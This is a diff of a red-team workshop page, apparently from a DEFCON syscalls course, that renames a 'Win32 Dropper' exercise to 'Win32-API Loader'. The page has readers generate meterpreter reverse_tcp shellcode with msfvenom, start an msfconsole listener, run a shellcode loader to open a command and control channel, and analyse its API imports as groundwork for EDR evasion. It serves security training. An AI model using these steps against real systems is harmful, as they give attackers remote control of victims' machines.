@@ -1,5 +1,5 @@
-## Exercise: Win32 Dropper
-In this exercise we will create our first shellcode dropper based on **high level APIs** or **Win32 APIs**. This dropper will more or less be the reference for further development into a direct syscall and indirect syscall dropper. Later in this text we call the Dropper Win32-Dropper. If you look at the figure below, you will see that we do not use direct or indirect syscalls at all. Instead we use the normal legitimate way like ``malware.exe`` -> ``Win32 APIs (kernel32.dll)`` -> ``Native APIs (ntdll.dll)`` -> ``syscall``.  
+## Exercise: Win32-API Loader
+In this exercise we will create our first shellcode loader based on **high level APIs** or **Win32 APIs**. This loader will more or less be the reference for further development into a direct syscall and indirect syscall loader. If you look at the figure below, you will see that we do not use direct or indirect syscalls at all. Instead we use the normal legitimate way like ``malware.exe`` -> ``Win32 APIs (kernel32.dll)`` -> ``Native APIs (ntdll.dll)`` -> ``syscall``.  
 <details>
 
 ![01](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/c211aee2-a1ee-4928-a61c-c3df8835788b)
@@ -7,22 +7,22 @@ In this exercise we will create our first shellcode dropper based on **high leve
 </details>
      
 ## Exercise tasks:
-### Build Win32 Dropper
+### Build Win32-API Loader
 | Task Nr. | Task Description |
 | :---:    | ---              |
-| 1         | Download the Win32-Dropper poc from the Code section of this chapter.                 |
+| 1         | Download the Win32-API Loader poc from the Code section of this chapter.                 |
 | 2         | In this case the code is already implemented in the poc. Your task is to create x64 meterpreter shellcode, copy it into the poc and compile it.                 |
 | 3         | Create and run a staged x64 meterpreter listener using msfconsole.                 |
 | 4         | Run your compiled .exe and check that a stable command and control channel opens.                  |
 
-### Analyse Win32 Dropper
+### Analyse Win32-API Loader
 | Task Nr. | Task Description |
 | :---:    | ---              |
-| 5         | Use the Visual Studio **dumpbin** tool to analyse the Win32-Dropper. Are any Win32 APIs being imported from kernel32.dll? Is the result what you expected?                  |
-| 6         | Use **x64dbg** to debug or analyse the Win32-Dropper. <ul><li>Check which Win32 APIs and native APIs are being imported. If they are being imported, from which module or memory location are they being imported? Is the result what you expected?</li><li>Check from which module or memory location the syscalls for the four APIs used are being executed. Is the result what you expected?</li></ul>                 |
+| 5         | Use the Visual Studio **dumpbin** tool to analyse the Win32-API Loader. Are any Win32 APIs being imported from kernel32.dll? Is the result what you expected?                  |
+| 6         | Use **x64dbg** to debug or analyse the Win32-API Loader. <ul><li>Check which Win32 APIs and native APIs are being imported. If they are being imported, from which module or memory location are they being imported? Is the result what you expected?</li><li>Check from which module or memory location the syscalls for the four APIs used are being executed. Is the result what you expected?</li></ul>                 |
 
 ## Visual Studio
-You can download the poc from the code section of this chapter. The technical functionality of the Win32-Dropper is relatively simple and therefore, in my opinion, perfectly suited to gradually develop the Win32-Dropper into a Low-Level-Dropper using direct system calls. In the Win32-Dropper we use the following Win32 APIs 
+You can download the poc from the code section of this chapter. The technical functionality of the Win32-API Loader is relatively simple and therefore, in my opinion, perfectly suited to gradually develop the Win32-API Loader into a Low-Level-Loader using direct system calls. In the Win32-API Loader we use the following Win32 APIs 
 - VirtualAlloc
 - WriteProcessMemory
 - CreateThread
@@ -153,7 +153,7 @@ int main() {
     
 ## Meterpreter Shellcode
 #### Task
-In this step, we will create our meterpreter shellcode for the Win32-Dropper poc with msfvenom in Kali Linux. To do this, we will use the following command and create x64 staged meterpreter shellcode.
+In this step, we will create our meterpreter shellcode for the Win32-API Loader poc with msfvenom in Kali Linux. To do this, we will use the following command and create x64 staged meterpreter shellcode.
 <details>
     
 **kali>**       
@@ -164,7 +164,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IPv4_Redirector_or_IPv4_Ka
 <img width="696" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/1867f9bb-96d5-4335-b7de-8c4ebd97d7a2">
 </p>
     
-The shellcode can then be copied into the Win32-Dropper poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.
+The shellcode can then be copied into the Win32-API Loader poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.
 <p align="center">
 <img width="479" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/dc893b2f-b919-4a82-a2e7-3b0d5b4f9b1f">
 </p>
@@ -173,7 +173,7 @@ The shellcode can then be copied into the Win32-Dropper poc by replacing the pla
 
 ## MSF-Listener
 #### Task
-Before we test the functionality of our Win32-Dropper, we need to create a listener within msfconsole.
+Before we test the functionality of our Win32-API Loader, we need to create a listener within msfconsole.
 <details>
     
 **kali>**
@@ -195,7 +195,7 @@ run
 </details>
  
     
-Once the listener has been successfully started, you can run your compiled high_level_dropper.exe. If all goes well, you should see an incoming command and control session 
+Once the listener has been successfully started, you can run your compiled Win32-API Loader. If all goes well, you should see an incoming command and control session 
 <details>
     
 <p align="center">
@@ -203,7 +203,7 @@ Once the listener has been successfully started, you can run your compiled high_
 </p>
 </details>
 
-## Dropper Analysis: dumpbin
+## Loader Analysis: dumpbin
 #### Task
 The Visual Studio tool dumpbin can be used to check which Windows APIs are imported via kernel32.dll. The following command can be used to check the imports. Which results do you expect?
 <details>
@@ -217,17 +217,17 @@ dumpbin /imports Win32-API.exe
     
 <details>
     <summary>Results</summary>   
-In the case of the Win32-Dropper, you should see that the Windows APIs VirtualAlloc, WriteProcessMemory, CreateThread and WaitForSingleObject are correctly imported into the Win32-Dropper from the kernel32.dll.
+In the case of the Win32-API Loader, you should see that the Windows APIs VirtualAlloc, WriteProcessMemory, CreateThread and WaitForSingleObject are correctly imported into the Win32-API Loader from the kernel32.dll.
 <p align="center">
 <img width="693" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/b14596b1-01b9-4c6d-9a13-7188aab8e42a">
 </p>
 </details>
 
     
-## Dropper Analysis: x64dbg
+## Loader Analysis: x64dbg
 #### Task
-The first step is to run your Win32-Dropper, check that the .exe is running and that a stable meterpreter C2 channel is open. 
-Then we open x64dbg and attach to the running process, note that if you open the Win32-Dropper directly in x64dbg you need to run the assembly first.
+The first step is to run your Win32-API Loader, check that the .exe is running and that a stable meterpreter C2 channel is open. 
+Then we open x64dbg and attach to the running process, note that if you open the Win32-API Loader directly in x64dbg you need to run the assembly first.
      
 <details>
 <p align="center">
@@ -240,12 +240,12 @@ Then we open x64dbg and attach to the running process, note that if you open the
 
 #### Task
 Then we want to check which APIs (Win32 or Native) or if the correct APIs are being imported and from which module or memory location. 
-Remember that no direct syscalls or similar are used in the Win32-Dropper. What results do you expect?
+Remember that no direct syscalls or similar are used in the Win32-API Loader. What results do you expect?
      
 <details>
     <summary>Results</summary>
      
-Checking the imported symbols in our Win32-Dropper, we should see that the Win32 APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread`` and ``WaitForSingleObject`` are imported from ``kernel32.dll``. So the result is the same as with dumpbin and seems to be valid.  
+Checking the imported symbols in our Win32-API Loader, we should see that the Win32 APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread`` and ``WaitForSingleObject`` are imported from ``kernel32.dll``. So the result is the same as with dumpbin and seems to be valid.  
      
 ![09](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/ac029189-6f5b-4f5d-b59e-0bb302220dd5)
      
@@ -279,10 +279,10 @@ The following illustration shows, that the ``syscall`` instruction and the ``ret
 ![15](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/fbd31d8b-975b-421c-a597-5698e2c2a55e)    
 
    
-## Summary: Win32-Dropper
+## Summary: Win32-API Loader
 - No direct system calls at all
-- Syscall execution via normal transition from high_level_dropper.exe -> kernel32.dll -> kernelbase.dll -> ntdll.dll -> syscall
-- Win32-Dropper imports Windows APIs from kernel32.dll...
+- Syscall execution via normal transition from Win32-API Loader.exe -> kernel32.dll -> kernelbase.dll -> ntdll.dll -> syscall
+- Win32-API Loader imports Windows APIs from kernel32.dll...
 - ...then accesses or imports the native functions from ntdll.dll...
 - ...and finally executes the code of the corresponding native function, including the syscall instruction.  
 - If an EDR uses user mode hooking in kernel32.dll or ntdll.dll, the contents of malware.exe are redirected to the EDR's hooking.dll.
